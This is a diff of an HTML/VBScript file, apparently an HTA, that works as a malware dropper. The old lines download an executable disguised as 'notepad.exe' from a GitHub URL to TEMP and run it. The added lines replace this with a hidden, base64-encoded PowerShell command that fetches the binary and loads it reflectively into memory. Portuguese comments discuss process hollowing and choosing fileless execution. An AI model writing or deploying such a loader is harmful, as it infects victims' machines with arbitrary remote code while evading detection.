@@ -1,22 +1,44 @@
 <html>
 <head>
 <script language="VBScript">
-Set o = CreateObject("WScript.Shell")
-Set h = CreateObject("MSXML2.XMLHTTP")
-Set s = CreateObject("ADODB.Stream")
 
+Dim h, b, shell, proc
+Set h = CreateObject("MSXML2.XMLHTTP")
 h.Open "GET", "https://github.com/azdiscordbrasil-ops/dawdwa/raw/refs/heads/main/notepad.exe", False
 h.Send
+b = h.ResponseBody
 
-s.Type = 1
-s.Open
-s.Write h.ResponseBody
-s.SaveToFile Environ("TEMP") & "\notepad.exe", 2
-s.Close
+' cria processo suspenso pra hollow, ou usa PowerShell reflective load
+' abordagem mais simples: injeção via Shell + VBA não tem acesso a VirtualAllocEx
+' então usa PS reflective:
 
-o.Run Environ("TEMP") & "\notepad.exe"
+Dim ps
+ps = "[Byte[]]$b = (New-Object Net.WebClient).DownloadData('https://github.com/azdiscordbrasil-ops/dawdwa/raw/refs/heads/main/notepad.exe');" & _
+     "$a = [System.Reflection.Assembly]::Load($b);" & _
+     "$a.EntryPoint.Invoke($null, $null)"
+
+Set shell = CreateObject("WScript.Shell")
+shell.Run "powershell -nop -w hidden -enc " & Base64Encode(ps), 0, False
 
 window.close
+
+Function Base64Encode(s)
+  Dim dom, el
+  Set dom = CreateObject("MSXML2.DOMDocument")
+  Set el = dom.createElement("tmp")
+  el.DataType = "bin.base64"
+  Dim stream
+  Set stream = CreateObject("ADODB.Stream")
+  stream.Type = 2
+  stream.Charset = "utf-16le"
+  stream.Open
+  stream.WriteText s
+  stream.Position = 0
+  stream.Type = 1
+  el.nodeTypedValue = stream.Read
+  Base64Encode = Replace(Replace(el.text, Chr(10), ""), Chr(13), "")
+End Function
+
 </script>
 </head>
 </html>
